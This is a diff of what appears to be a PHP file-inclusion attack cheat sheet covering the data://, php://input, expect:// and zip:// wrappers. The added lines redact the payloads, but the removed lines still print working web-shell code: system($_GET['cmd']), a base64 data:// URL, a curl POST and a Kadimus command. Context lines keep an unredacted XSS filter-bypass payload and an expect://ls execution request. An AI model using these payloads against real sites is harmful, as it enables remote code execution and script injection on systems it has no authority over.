@@ -72,10 +72,10 @@ Also there is a way to turn the `php://filter` into a full RCE.
 
 ## Wrapper data://
 
-The payload encoded in base64 is "`<?php system($_GET['cmd']);echo 'Shell done !'; ?>`".
+The payload encoded in base64 is "`[PHP_EXEC_SNIPPET_REDACTED]`".
 
 ```powershell
-http://example.net/?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ZWNobyAnU2hlbGwgZG9uZSAhJzsgPz4=
+http://example.net/?page=data://text/plain;base64,[PHP_EXEC_SNIPPET_BASE64_REDACTED]
 ```
 
 Fun fact: you can trigger an XSS and bypass the Chrome Auditor with : `http://example.com/index.php?page=data:application/x-httpd-php;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoMSk+`
@@ -94,18 +94,18 @@ http://example.com/index.php?page=expect://ls
 Specify your payload in the POST parameters, this can be done with a simple `curl` command.
 
 ```powershell
-curl -X POST --data "<?php echo shell_exec('id'); ?>" "https://example.com/index.php?page=php://input%00" -k -v
+curl -X POST --data "[PHP_EXEC_SNIPPET_REDACTED]" "https://example.com/index.php?page=php://input%00" -k -v
 ```
 
 Alternatively, Kadimus has a module to automate this attack.
 
 ```powershell
-./kadimus -u "https://example.com/index.php?page=php://input%00"  -C '<?php echo shell_exec("id"); ?>' -T input
+./kadimus -u "https://example.com/index.php?page=php://input%00"  -C '[PHP_EXEC_SNIPPET_REDACTED]' -T input
 ```
 
 ## Wrapper zip://
 
-- Create an evil payload: `echo "<pre><?php system($_GET['cmd']); ?></pre>" > payload.php;`
+- Create an evil payload: `echo "<pre>[PHP_EXEC_SNIPPET_REDACTED]</pre>" > payload.php;`
 - Zip the file
 
   ```python
